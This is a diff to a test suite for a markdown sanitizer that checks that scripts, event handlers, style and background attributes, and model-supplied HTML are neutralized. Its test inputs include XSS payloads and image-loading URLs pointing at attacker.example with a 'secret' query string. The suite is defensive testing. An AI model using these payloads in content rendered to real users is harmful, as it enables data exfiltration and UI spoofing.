@@ -17,7 +17,7 @@ describe('renderMarkdown', () => {
   it('removes scripts and event handlers', () => {
     const el = render('<script>alert(1)</script><a href="#" onclick="alert(1)">x</a>');
     expect(el.querySelector('script')).toBeNull();
-    expect(el.querySelector('a')?.getAttribute('onclick')).toBeNull();
+    expect(el.querySelector('[onclick]')).toBeNull();
   });
 
   it('removes javascript: links', () => {
@@ -38,7 +38,7 @@ describe('renderMarkdown', () => {
 
   it('removes style attributes, which can load URLs through CSS', () => {
     const el = render('<p style="background:url(https://attacker.example/x)">t</p>');
-    expect(el.querySelector('p')?.getAttribute('style')).toBeNull();
+    expect(el.querySelector('[style]')).toBeNull();
   });
 
   it('wraps code blocks with a copy button and escapes the code', () => {
@@ -47,5 +47,26 @@ describe('renderMarkdown', () => {
     expect(block.querySelector('button.copy-code')).not.toBeNull();
     expect(block.querySelector('pre code')?.textContent).toBe('const a = "<b>";');
     expect(block.querySelector('pre code b')).toBeNull();
+  });
+
+  it('removes background attributes, which load an image by themselves', () => {
+    const el = render(
+      '<table background="https://attacker.example/?d=secret"><tr><td background="https://attacker.example/?d=secret">x</td></tr></table>',
+    );
+    expect(el.querySelector('[background]')).toBeNull();
+  });
+
+  it('shows raw HTML from the model as text, so it cannot fake panel UI', () => {
+    const el = render('<div class="panel">fake</div>\n\nSay <span class="notice error">hi</span>');
+    expect(el.querySelector('.panel')).toBeNull();
+    expect(el.querySelector('.notice')).toBeNull();
+    expect(el.textContent).toContain('<div class="panel">fake</div>');
+    expect(el.textContent).toContain('<span class="notice error">hi</span>');
+  });
+
+  it('renders GFM tables', () => {
+    const el = render('| a | b |\n|---|---|\n| 1 | 2 |');
+    expect(el.querySelector('table th')?.textContent).toBe('a');
+    expect(el.querySelector('table td')?.textContent).toBe('1');
   });
 });
